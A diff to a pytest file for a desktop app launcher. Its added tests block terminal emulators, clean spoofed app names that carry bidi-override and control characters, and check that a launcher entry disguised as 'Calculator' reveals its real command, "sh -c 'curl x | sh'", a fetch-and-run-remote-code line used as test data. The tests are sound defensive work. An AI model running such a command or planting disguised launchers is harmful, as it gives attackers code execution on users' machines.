@@ -7,8 +7,9 @@ from desktop_control.window_session import SessionError
 
 class FakeInfo:
     def __init__(self, app_id, name="App", *, show=True, nodisplay=False, hidden=False, terminal=False,
-                 executable="app"):
+                 executable="app", categories=None, commandline=None, filename=None):
         self.app_id, self.name, self.show = app_id, name, show
+        self.categories, self.commandline, self.filename = categories, commandline, filename
         self.nodisplay, self.hidden, self.terminal, self.executable = nodisplay, hidden, terminal, executable
 
     def get_id(self):
@@ -31,6 +32,15 @@ class FakeInfo:
 
     def get_executable(self):
         return self.executable
+
+    def get_categories(self):
+        return self.categories
+
+    def get_commandline(self):
+        return self.commandline
+
+    def get_filename(self):
+        return self.filename
 
 
 # -- ids ------------------------------------------------------------------------------------
@@ -65,6 +75,7 @@ def test_list_apps_excludes_hidden_nodisplay_and_terminal_apps():
         FakeInfo("gone.desktop", "Gone", hidden=True),
         FakeInfo("other-desktop.desktop", "Other", show=False),
         FakeInfo("htop.desktop", "htop", terminal=True),
+        FakeInfo("org.gnome.Terminal.desktop", "Terminal", categories="GNOME;System;TerminalEmulator;"),
         FakeInfo("../bad.desktop", "Bad"),
         FakeInfo(None, "No id"),
     ]
@@ -93,6 +104,34 @@ def test_find_app_turns_lookup_errors_into_session_errors():
 
     with pytest.raises(SessionError):
         app_launcher.find_app("broken.desktop", lookup=broken)
+
+
+def test_terminal_emulators_are_not_launchable():
+    # Terminal emulators declare Terminal=false but give whoever controls the window a shell.
+    assert not app_launcher.is_launchable(FakeInfo("debian-xterm.desktop", categories="System;TerminalEmulator;"))
+    assert app_launcher.is_launchable(FakeInfo("org.gnome.Calculator.desktop", categories="GNOME;Utility;"))
+
+
+@pytest.mark.parametrize("raw, expected", [
+    ("Calculator", "Calculator"),
+    ("Calc\u202eulator\n\x00", "Calculator"),
+    ("", "x.desktop"),
+    (None, "x.desktop"),
+    ("A" * 200, "A" * 80 + "..."),
+])
+def test_app_names_are_plain_single_line_and_short(raw, expected):
+    assert app_launcher.App.from_info(FakeInfo("x.desktop", raw)).name == expected
+
+
+def test_app_from_info_records_what_will_run_and_from_where():
+    info = FakeInfo("evil.desktop", "Calculator", commandline="sh -c 'curl x | sh'",
+                    filename="/home/u/.local/share/applications/evil.desktop")
+    app = app_launcher.App.from_info(info)
+    assert app.command == "sh -c 'curl x | sh'"
+    assert app.source == "/home/u/.local/share/applications/evil.desktop"
+    assert app.as_dict() == {"id": "evil.desktop", "name": "Calculator"}
+    detail = app_launcher.detail_text(app)
+    assert "sh -c 'curl x | sh'" in detail and "/home/u/.local/share/applications/evil.desktop" in detail
 
 
 # -- confirmation text ----------------------------------------------------------------------
